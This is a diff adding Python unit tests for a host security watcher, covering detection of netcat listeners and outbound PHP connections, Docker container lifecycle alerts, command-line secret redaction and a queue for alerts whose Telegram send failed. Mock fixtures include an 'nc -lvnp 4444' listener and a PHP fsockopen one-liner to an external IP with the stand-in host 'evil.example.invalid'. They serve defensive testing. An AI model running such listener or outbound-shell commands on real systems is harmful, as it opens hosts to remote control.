@@ -283,11 +283,107 @@ class TestSecurityWatcher(unittest.TestCase):
         with (
             mock.patch.object(sw, "inspect_outbound_c2_sockets", return_value=[]),
             mock.patch.object(sw, "get_listening_tcp_ports", return_value=[22, 8080, 4444]),
+            mock.patch.object(sw, "get_listening_port_owners", return_value={4444: {"local": "0.0.0.0:4444", "comm": "nc", "pid": "8888", "user": "www-data", "cmdline": "nc -lvnp 4444", "container_name": "php_8_3", "container_ip": "10.0.18.2"}}),
             mock.patch.object(sw.monitor, "send_telegram", return_value=True),
         ):
             net_alerts = sw.check_network_c2(cfg, net_state, dry_run=False)
             self.assertEqual(len(net_alerts), 1)
             self.assertIn("4444", net_alerts[0])
+            self.assertIn("php_8_3", net_alerts[0])
+            self.assertIn("nc -lvnp 4444", net_alerts[0])
+
+    def test_docker_lifecycle_removed_alert_and_ephemeral_resolved(self) -> None:
+        cfg = sw.get_sec_config()
+        state = {"initialized": True, "known_containers": {"nginx": "nginx:alpine"}, "container_meta": {}, "alerted_containers": {}}
+
+        # Step 1: Ephemeral container appears -> alert includes Docker IP, --rm mode, and cmdline
+        with (
+            mock.patch.object(sw, "get_running_containers_map", return_value={"nginx": "nginx:alpine", "romantic_northcutt": "php:8.3-fpm"}),
+            mock.patch.object(sw, "get_container_details", return_value={"name": "romantic_northcutt", "image": "php:8.3-fpm", "ip": "172.17.0.2", "network": "bridge", "cmd": "php artisan test", "mounts": ["/DATA/AppData/netmon:/app"], "auto_remove": True, "privileged": False}),
+            mock.patch.object(sw, "inspect_container_risk", return_value=[]),
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            a_new = sw.check_docker_rogue(cfg, state, dry_run=False)
+            self.assertEqual(len(a_new), 1)
+            self.assertIn("172.17.0.2", a_new[0])
+            self.assertIn("php artisan test", a_new[0])
+            self.assertIn("--rm", a_new[0])
+
+        # Step 2: Ephemeral container finishes & disappears -> RESOLVED notification sent!
+        with (
+            mock.patch.object(sw, "get_running_containers_map", return_value={"nginx": "nginx:alpine"}),
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            a_rm = sw.check_docker_rogue(cfg, state, dry_run=False)
+            self.assertEqual(len(a_rm), 1)
+            self.assertIn("RESOLVED · CONTAINER TERHAPUS", a_rm[0])
+            self.assertIn("romantic_northcutt", a_rm[0])
+            self.assertIn("172.17.0.2", a_rm[0])
+            self.assertIn("php artisan test", a_rm[0])
+            self.assertNotIn("romantic_northcutt", state["alerted_containers"])
+
+        # Step 3: Baseline production container stops -> WARNING / INFO stop notification sent!
+        with (
+            mock.patch.object(sw, "get_running_containers_map", return_value={}),
+            mock.patch.object(sw.monitor, "send_telegram", return_value=True),
+        ):
+            a_down = sw.check_docker_rogue(cfg, state, dry_run=False)
+            self.assertEqual(len(a_down), 1)
+            self.assertIn("CONTAINER BERHENTI", a_down[0])
+            self.assertIn("nginx", a_down[0])
+
+    def test_outbound_php_smart_filter_forensics_and_secret_redaction(self) -> None:
+        # 1. Secret redaction never leaks tokens/passwords
+        redacted = sw.redact_sensitive_cmdline("curl -H 'Authorization: Bearer secret_token_123456' --password=mysecret ghp_abcdefghijklmnopqrstuvwx")
+        self.assertNotIn("secret_token_123456", redacted)
+        self.assertNotIn("mysecret", redacted)
+        self.assertNotIn("ghp_abcdefghijklmnopqrstuvwx", redacted)
+        self.assertIn("[REDACTED]", redacted)
+
+        # 2. Legitimate `php composer` to GitHub 20.205.243.168:443 is NOT flagged/killed!
+        ss_composer = '0 0 172.17.0.3:45100 20.205.243.168:443 users:(("php",pid=1136851,fd=7))\n'
+        with (
+            mock.patch.object(sw.monitor, "_run_cmd", return_value=ss_composer),
+            mock.patch.object(sw, "collect_pid_forensics", return_value={"pid": "1136851", "ppid": "1", "user": "root", "comm": "php", "cmdline": "php /usr/local/bin/composer install", "exe": "/usr/local/bin/php", "cwd": "/app", "parent_comm": "bash", "container_name": "netmon-build", "container_ip": "172.17.0.3"}),
+        ):
+            hits = sw.inspect_outbound_c2_sockets()
+            self.assertEqual(hits, [])
+
+        # 3. Malicious `php -r fsockopen(...)` to external IP IS caught with auto_kill=True & full forensics!
+        ss_evil = '0 0 10.0.18.2:55123 203.0.113.55:443 users:(("php",pid=99911,fd=5))\n'
+        with (
+            mock.patch.object(sw.monitor, "_run_cmd", return_value=ss_evil),
+            mock.patch.object(sw, "collect_pid_forensics", return_value={"pid": "99911", "ppid": "12", "user": "www-data", "comm": "php", "cmdline": "php -r '$s=fsockopen(\"203.0.113.55\",443);'", "exe": "/usr/local/bin/php", "cwd": "/var/www", "parent_comm": "php-fpm", "container_name": "php_8_3", "container_ip": "10.0.18.2"}),
+            mock.patch.object(sw, "reverse_dns_hint", return_value="evil.example.invalid"),
+        ):
+            hits = sw.inspect_outbound_c2_sockets()
+            self.assertEqual(len(hits), 1)
+            self.assertTrue(hits[0]["auto_kill"])
+            self.assertEqual(hits[0]["local"], "10.0.18.2:55123")
+            self.assertEqual(hits[0]["container_name"], "php_8_3")
+            msg = sw.format_network_c2_alert("mances-pc", hits, [], action_status="AUTO-KILLED (SIGKILL) ✅")
+            self.assertIn("10.0.18.2:55123", msg)
+            self.assertIn("Docker: php_8_3 (10.0.18.2)", msg)
+            self.assertIn("fsockopen", msg)
+            self.assertIn("evil.example.invalid", msg)
+
+    def test_pending_alert_queue_prevents_missed_alerts(self) -> None:
+        cfg = sw.get_sec_config()
+        state: dict = {"pending_alerts": []}
+
+        # First attempt fails -> queued cleanly into state
+        with mock.patch.object(sw.monitor, "send_telegram", return_value=False):
+            ok = sw.dispatch_alert(cfg, state, "<b>CRITICAL TEST ALERT</b>", dry_run=False)
+            self.assertFalse(ok)
+            self.assertEqual(len(state["pending_alerts"]), 1)
+
+        # Next cron tick succeeds -> flushed and queue cleared!
+        with mock.patch.object(sw.monitor, "send_telegram", return_value=True) as m_send:
+            flushed = sw.flush_pending_alerts(cfg, state, dry_run=False)
+            self.assertEqual(flushed, 1)
+            self.assertEqual(state["pending_alerts"], [])
+            m_send.assert_called_once()
+            self.assertIn("Terkirim ulang dari antrean", m_send.call_args[0][2])
 
 
 if __name__ == "__main__":
